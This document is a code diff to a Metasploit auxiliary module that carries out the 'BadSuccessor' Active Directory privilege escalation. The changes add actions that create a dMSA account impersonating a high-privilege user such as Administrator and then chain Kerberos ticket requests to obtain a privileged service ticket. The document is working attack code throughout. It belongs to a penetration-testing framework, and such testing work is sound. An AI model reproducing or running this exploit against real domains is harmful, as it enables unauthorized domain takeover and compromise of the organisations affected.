@@ -6,13 +6,12 @@
 require 'pry-byebug'
 
 class MetasploitModule < Msf::Auxiliary
-  Rank = ExcellentRanking
 
   include Msf::Exploit::Remote::LDAP
   include Rex::Proto::LDAP
   include Msf::OptionalSession::LDAP
   include Msf::Exploit::Remote::LDAP::ActiveDirectory
-  #include Msf::Exploit::Remote::CheckModule
+  prepend Msf::Exploit::Remote::AutoCheck
 
   # LDAP_SERVER_SD_FLAGS constant definition, taken from https://ldapwiki.com/wiki/LDAP_SERVER_SD_FLAGS_OID
   LDAP_SERVER_SD_FLAGS_OID = '1.2.840.113556.1.4.801'.freeze
@@ -34,8 +33,8 @@ class MetasploitModule < Msf::Auxiliary
         },
         'Author' => [
           'AngelBoy', # discovery
-          'Spencer McIntyre',   # Help with the Kerberos Bits
-          'jheysel-r7'  # module
+          'Spencer McIntyre', # Help with the Kerberos Bits
+          'jheysel-r7' # module
         ],
         'References' => [
           [ 'URL', 'https://www.akamai.com/blog/security-research/abusing-dmsa-for-privilege-escalation-in-active-directory?&vid=badsuccessor-demo-video'],
@@ -58,34 +57,39 @@ class MetasploitModule < Msf::Auxiliary
           'Stability' => [ CRASH_SAFE, ],
           'SideEffects' => [ ARTIFACTS_ON_DISK, ],
           'Reliability' => [ REPEATABLE_SESSION, ]
-        }
+        },
+        'Actions' => [
+          [ 'CREATE_DMSA', { 'Description' => 'Create a dMSA account which impersonates a high privilege user' } ],
+          [ 'GET_TICKET', { 'Description' => 'Requests a series of tickets to give the user a ticket which can be used in the context of whomst the dMSA account impersonates' } ],
+        ],
+        'DefaultAction' => 'CREATE_DMSA'
       )
     )
     register_options([
-                       OptString.new('DMSA_ACCOUNT_NAME', [true, 'The name of the dMSA account to be created']),
-                       OptString.new('ACCOUNT_TO_IMPERSONATE', [true, 'The name of the dMSA account to be created', 'Administrator']),
-                       OptString.new('DC_FQDM', [true, 'The fqdn of the domain controller, to be used in determining if the DC is vulnerable']),
-                     ])
+      OptString.new('DMSA_ACCOUNT_NAME', [true, 'The name of the dMSA account to be create or request tickets for']),
+      OptString.new('ACCOUNT_TO_IMPERSONATE', [true, 'The name of the dMSA account to be created', 'Administrator'], conditions: %w[ACTION == CREATE_DMSA]),
+      OptString.new('DC_FQDN', [true, 'The fqdn of the domain controller, to be used in determining if the DC is vulnerable']),
+      OptString.new('SERVICE', [true, 'The Service you wish to get a high privilege ticket for', 'cifs'], conditions: %w[ACTION == GET_TICKET]),
+    ])
   end
 
-  #TODO check method?
   def windows_version_vulnerable?
-    #TODO - should we just resolve the domain name of the RHOST value
-    fqdn = datastore['DC_FQDM']
-    filter = "(objectClass=domain)"
+    # TODO: - should we just resolve the domain name of the RHOST value
+    fqdn = datastore['DC_FQDN']
+    filter = '(objectClass=domain)'
     attributes = ['msds-behavior-version']
-    dc_functional_level =  @ldap.search(base: @base_dn, filter: filter, attributes: attributes)
+    dc_functional_level = @ldap.search(base: @base_dn, filter: filter, attributes: attributes)
 
     raise Net::LDAP::Error "Unable to retrieve Windows version information for #{fqdn}" if dc_functional_level.blank?
 
     dc_functional_level = dc_functional_level.first
-    version = dc_functional_level["msds-behavior-version"].first
+    version = dc_functional_level['msds-behavior-version'].first
 
     unless version.to_i == 10
-      print_error("This module only works against domains running at the Windows 2025 functional level.")
+      print_error('This module only works against domains running at the Windows 2025 functional level.')
       return false
     end
-    print_good("The domain is running at the Windows 2025 functional level, which is vulnerable to BadSuccessor.")
+    print_good('The domain is running at the Windows 2025 functional level, which is vulnerable to BadSuccessor.')
     true
   end
 
@@ -120,7 +124,7 @@ class MetasploitModule < Msf::Auxiliary
         print_good(" - #{ou}")
       end
 
-      Exploit::CheckCode::Vulnerable
+      Exploit::CheckCode::Appears
     end
   end
 
@@ -131,7 +135,6 @@ class MetasploitModule < Msf::Auxiliary
     attributes = ['distinguishedName', 'name', 'objectClass', 'nTSecurityDescriptor']
     entries = query_ldap_server(filter, attributes)
     entries.each do |entry|
-
       if adds_obj_grants_permissions?(@ldap, entry, SecurityDescriptorMatcher::Allow.any(%i[WP]))
         organizational_units << entry[:dn].first
       end
@@ -165,20 +168,21 @@ class MetasploitModule < Msf::Auxiliary
     returned_entries
   end
 
-  def create_dmsa(account_name, writeable_dn)
+  def create_dmsa(account_name, writeable_dn, group_membership)
     sam_account_name = account_name + '$' unless account_name.ends_with?('$')
-    dn  = "CN=#{account_name},#{writeable_dn}"
+    dn = "CN=#{account_name},#{writeable_dn}"
     print_status("Attempting to create dmsa account cn: #{account_name}, dn: #{dn}")
 
     dmsa_attributes = {
-      'objectclass' => ["top", "person", "organizationalPerson", "user", "computer", "msDS-DelegatedManagedServiceAccount"],
+      'objectclass' => ['top', 'person', 'organizationalPerson', 'user', 'computer', 'msDS-DelegatedManagedServiceAccount'],
       'cn' => [account_name],
-      'useraccountcontrol' => ["4096"],
+      'useraccountcontrol' => ['4096'],
       'samaccountname' => [sam_account_name],
-      'dnshostname' => ["dontcare.com"],
-      'msds-supportedencryptiontypes' => ["28"],
-      'msds-managedpasswordinterval' => ["30"],
-      'msds-delegatedmsastate' => ["0"],
+      'dnshostname' => ['dontcare.com'],
+      'msds-supportedencryptiontypes' => ['28'],
+      'msds-managedpasswordinterval' => ['30'],
+      'msds-groupmsamembership' => [group_membership],
+      'msds-delegatedmsastate' => ['0'],
       'name' => [account_name]
     }
 
@@ -188,13 +192,13 @@ class MetasploitModule < Msf::Auxiliary
 
       case res.code
       when Net::LDAP::ResultCodeInsufficientAccessRights
-        print_error("Insufficient access to create dMSA seed")
+        fail_with(Failure::BadConfig, 'Insufficient access to create dMSA seed')
       when Net::LDAP::ResultCodeEntryAlreadyExists
-        print_error("Seed object #{account_name} already exists")
+        fail_with(Failure::BadConfig, "Seed object #{account_name} already exists")
       when Net::LDAP::ResultCodeConstraintViolation
-        print_error("Constraint violation: #{res.error_message}")
+        fail_with(Failure::UnexpectedReply, "Constraint violation: #{res.error_message}")
       else
-        print_error("#{res.message}: #{res.error_message}")
+        fail_with(Failure::UnexpectedReply, "#{res.message}: #{res.error_message}")
       end
 
       return false
@@ -202,7 +206,6 @@ class MetasploitModule < Msf::Auxiliary
 
     print_good("Created dmsa #{account_name}")
     true
-
   end
 
   def ms_security_descriptor_control(flags)
@@ -212,17 +215,17 @@ class MetasploitModule < Msf::Auxiliary
 
   def build_ace(sid)
     Rex::Proto::MsDtyp::MsDtypAce.new({
-                                        header: {
-                                          ace_type: Rex::Proto::MsDtyp::MsDtypAceType::ACCESS_ALLOWED_ACE_TYPE
-                                        },
-                                        body: {
-                                          access_mask: Rex::Proto::MsDtyp::MsDtypAccessMask::ALL,
-                                          sid: sid
-                                        }
-                                      })
+      header: {
+        ace_type: Rex::Proto::MsDtyp::MsDtypAceType::ACCESS_ALLOWED_ACE_TYPE
+      },
+      body: {
+        access_mask: Rex::Proto::MsDtyp::MsDtypAccessMask::ALL,
+        sid: sid
+      }
+    })
   end
 
-  #TODO finish this method
+  # TODO: finish this method
   def grant_write_all_properties(dmsa_dn, user_sid)
     print_status("Granting 'Write all properties' permission for dMSA object: #{dmsa_dn}")
 
@@ -248,13 +251,6 @@ class MetasploitModule < Msf::Auxiliary
         sid: Rex::Proto::MsDtyp::MsDtypSid.new(user_sid)
       }
     })
-
-    your_sid = "S-1-5-21-549140833-564715882-1385822508-1103"
-    puts "Effective ACEs with WRITE_DAC for #{your_sid}:"
-
-    security_descriptor.dacl.aces.each do |ace|
-        require 'pry-byebug'; binding.pry if ace.body.sid == your_sid && (ace[:protocol] & 0x10 != 0)
-    end
 
     security_descriptor.dacl[:aces] << ace
     print_status("Added ACE for 'Write all properties' with access mask 0x20")
@@ -286,33 +282,61 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def query_account(account_name, writeable_dn)
-    filter = Net::LDAP::Filter.eq("cn", account_name)
+    filter = Net::LDAP::Filter.eq('cn', account_name)
     entry = nil
     @ldap.search(base: writeable_dn, filter: filter) do |e|
       entry = e
     end
 
     if entry.nil?
-      print_error("Original object not found")
+      print_error('Original object not found')
       exit
     end
 
     attrs_to_copy = {}
     entry.each do |attr, values|
-      next unless %w[msds-managedaccountprecededbylink msds-delegatedmsastate].include?(attr.to_s)
+      next unless %w[msds-managedaccountprecededbylink msds-delegatedmsastate msds-groupmsamembership].include?(attr.to_s)
+
       attrs_to_copy[attr.to_s] = values.map(&:to_s)
     end
 
     attrs_to_copy.each do |key, value|
       if value.is_a?(Array)
-        print_status("#{key} => [#{value.map { |v| v.inspect }.join(', ')}]")
+        print_status("#{key} => [#{value.map(&:inspect).join(', ')}]")
       else
         print_status("#{key} => #{value.inspect}")
       end
     end
   end
 
-  def run
+  def query_user_info(ldap, base_dn, username)
+    filter = Net::LDAP::Filter.eq('sAMAccountName', username)
+    attributes = ['DN', 'objectSID', 'objectClass', 'primarygroupID']
+    entry = nil
+
+    ldap.search(base: base_dn, filter: filter, attributes: attributes) do |result|
+      entry = result
+    end
+
+    if entry.nil?
+      fail_with(Failure::NotFound, "User #{username} not found in LDAP directory.")
+    end
+
+    entry
+  end
+
+  def get_group_memebership(ldap)
+    currrent_user_info = query_user_info(ldap, @base_dn, datastore['LDAPUsername'])
+    sid = Rex::Proto::MsDtyp::MsDtypSid.read(currrent_user_info[:objectsid].first)
+
+    sd = Rex::Proto::MsDtyp::MsDtypSecurityDescriptor.from_sddl_text(
+      "O:BAD:(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;#{sid})",
+      domain_sid: sid.rpartition('-').first
+    )
+    sd
+  end
+
+  def action_create_dmsa
     ldap_connect do |ldap|
       validate_bind_success!(ldap)
       if (@base_dn = datastore['BASE_DN'])
@@ -326,6 +350,7 @@ class MetasploitModule < Msf::Auxiliary
       end
 
       @ldap = ldap
+      group_membership = get_group_memebership(ldap)
 
       # Get vulnerable OUs
       ous = get_ous_we_can_write_to
@@ -334,20 +359,99 @@ class MetasploitModule < Msf::Auxiliary
         print_good(" - #{ou}")
       end
 
-      writeable_dn = ous.first
-      fail_with(Failure::NoTarget, "There are no Organization Units we can write to, the exploit can not continue") if ous.empty?
-      print_good("Found #{ous.length} OUs we can write to")
-      create_dmsa(datastore['DMSA_ACCOUNT_NAME'], writeable_dn)
+      writeable_dn = ous.last
+      fail_with(Failure::NoTarget, 'There are no Organization Units we can write to, the exploit can not continue') if ous.empty?
+      create_dmsa(datastore['DMSA_ACCOUNT_NAME'], writeable_dn, group_membership.to_binary_s)
 
       sam_account_name = datastore['DMSA_ACCOUNT_NAME'] + '$' unless datastore['DMSA_ACCOUNT_NAME'].ends_with?('$')
       user_raw_filter = "(sAMAccountName=#{sam_account_name})"
       attributes = ['DN', 'objectSID', 'objectClass', 'primarygroupID']
-      our_account = ldap.search(base: @base_dn, filter: user_raw_filter, attributes: attributes)&.first
-      #TODO I already have FullControl over this dMSA - this might not always be the case
-      #TODO It's possible you'll only end up with Owner (and in turn WriteDacl) which will require the module to edit the Dacl so we can then set the dmsa attributes to complete the dMSA account migration to impersonate the higher privileged account
-      #grant_write_all_properties("CN=#{datastore['DMSA_ACCOUNT_NAME']},#{writeable_dn}", Rex::Proto::MsDtyp::MsDtypSid.read(our_account[:objectsid].first))
-      set_dmsa_attributes("CN=#{datastore['DMSA_ACCOUNT_NAME']},#{writeable_dn}","2", "CN=#{datastore['ACCOUNT_TO_IMPERSONATE']},CN=Users,DC=msf,DC=local")
+      ldap.search(base: @base_dn, filter: user_raw_filter, attributes: attributes)&.first
+      # TODO: I already have FullControl over this dMSA - this might not always be the case
+      # TODO It's possible you'll only end up with Owner (and in turn WriteDacl) which will require the module to edit the Dacl so we can then set the dmsa attributes to complete the dMSA account migration to impersonate the higher privileged account
+      # grant_write_all_properties("CN=#{datastore['DMSA_ACCOUNT_NAME']},#{writeable_dn}", Rex::Proto::MsDtyp::MsDtypSid.read(our_account[:objectsid].first))
+      set_dmsa_attributes("CN=#{datastore['DMSA_ACCOUNT_NAME']},#{writeable_dn}", '2', "CN=#{datastore['ACCOUNT_TO_IMPERSONATE']},CN=Users,#{@base_dn}")
       query_account(datastore['DMSA_ACCOUNT_NAME'], writeable_dn)
     end
+  end
+
+  def run_get_ticket_module(mod, opts = {})
+    opts.each do |key, value|
+      option_name = key.to_s
+
+      if value == :unset
+        mod.datastore.unset(option_name)
+      else
+        mod.datastore[option_name] = value
+      end
+    end
+
+    mod.run_simple(
+      'LocalInput' => Rex::Ui::Text::Input::Stdio.new,
+      'LocalOutput' => Rex::Ui::Text::Output::Stdio.new
+    )
+  end
+
+  def action_get_ticket
+    mod_refname = 'admin/kerberos/get_ticket'
+
+    print_status("Loading #{mod_refname}")
+    get_ticket_module = framework.modules.create(mod_refname)
+
+    unless get_ticket_module
+      print_error("Failed to load module: #{mod_refname}")
+      return
+    end
+
+    # First get a TGT for the attacker who created the dmsa account:
+    get_user_tgt_options = {
+      'DMSA' => false,
+      'DOMAIN' => datastore['LDAPDomain'],
+      'PASSWORD' => datastore['LDAPPassword'],
+      'rhosts' => datastore['RHOST'],
+      'username' => datastore['LDAPUsername'],
+      'SPN' => "krbtgt/#{datastore['LDAPDomain']}",
+      'action' => 'get_tgt',
+      'krb5ccname' => :unset,
+      'impersonate' => :unset,
+      'cert_file' => :unset
+    }
+
+    user_tgt = run_get_ticket_module(get_ticket_module, get_user_tgt_options)
+    print_good("Obtained TGT for the user #{datastore['LDAPUsername']}")
+    impersonate = datastore['DMSA_ACCOUNT_NAME'] + '$' unless datastore['DMSA_ACCOUNT_NAME'].ends_with?('$')
+    # Secondly get a TGT for dMSA impersonating the target account:
+    get_dmsa_tgs_options = {
+      'DMSA' => true,
+      'DOMAIN' => datastore['LDAPDomain'],
+      'PASSWORD' => datastore['LDAPPassword'],
+      'rhosts' => datastore['RHOST'],
+      'username' => datastore['LDAPUsername'],
+      'SPN' => "krbtgt/#{datastore['LDAPDomain']}",
+      'action' => 'get_tgs',
+      'IMPERSONATE' => impersonate,
+      'krb5ccname' => user_tgt[:path]
+    }
+
+    dmsa_tgs = run_get_ticket_module(get_ticket_module, get_dmsa_tgs_options)
+    print_good("Obtained TGS for dMSA #{datastore['DMSA_ACCOUNT_NAME']}")
+    print_good("PATH IS GOOD: #{dmsa_tgs[:path]}")
+
+    # Lastly request the ticket for the desired service:
+    get_priv_esc_tgs_options = {
+      'DMSA' => false,
+      'username' => impersonate,
+      'SPN' => "#{datastore['SERVICE']}/#{datastore['DC_FQDN']}",
+      'action' => 'get_tgs',
+      'krb5ccname' => dmsa_tgs[:path],
+      'PASSWORD' => :unset,
+      'IMPERSONATE' => :unset
+    }
+
+    run_get_ticket_module(get_ticket_module, get_priv_esc_tgs_options)
+  end
+
+  def run
+    send("action_#{action.name.downcase}")
   end
 end
